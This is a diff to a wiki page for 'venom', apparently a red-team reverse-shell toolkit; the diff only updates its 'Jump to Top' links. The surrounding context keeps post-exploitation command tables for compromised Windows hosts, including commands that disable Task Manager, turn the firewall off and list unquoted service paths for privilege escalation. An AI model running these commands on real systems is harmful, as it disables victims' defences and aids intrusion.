@@ -35,7 +35,7 @@
 **(\*\*)** Requires files manual download from target host.<br />
 **(\*\*\*)** Requires administrator privileges on rev tcp shell<br />
 
-**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-synopsis)**<br />
+**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
 <br /><br />
 
 ### :octocat: Host-NetWork
@@ -44,7 +44,7 @@
 |---|---|
 |cmd /R ipconfig /displaydns \| findstr /C:"Record Name" /C:"A (Host) Record"|List Remote-Host DNS Entrys|
 
-**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-synopsis)**<br />
+**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
 <br /><br />
 
 ### :octocat: Host-FileSystem
@@ -60,7 +60,7 @@
 |cmd /R REG ADD HKCU\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableTaskMgr /t REG_DWORD /d 1 /f|Disable Task Manager|
 |NET SESSION && if %ERRORLEVEL% EQU 0 (netsh advfirewall set allprofiles state off)|Stop remote firewall|
 
-**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-synopsis)**<br />
+**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
 <br /><br />
 
 ### :octocat: Host-Credentials
@@ -69,7 +69,7 @@
 |---|---|
 |gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode\|Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows*" -and $_.PathName -notlike '"*"'} \| select PathName,DisplayName,Name|List Remote-Host Unquoted Service Paths.|
 
-**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-synopsis)**<br />
+**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
 <br /><br />
 
 ### :octocat: Auxiliary-Modules
@@ -83,7 +83,7 @@
 
 **(\*\*)** Requires files manual download from target host.<br />
 
-**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-synopsis)**<br />
+**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
 <br /><br />
 
 ## :octocat: SSA RedTeam @2020
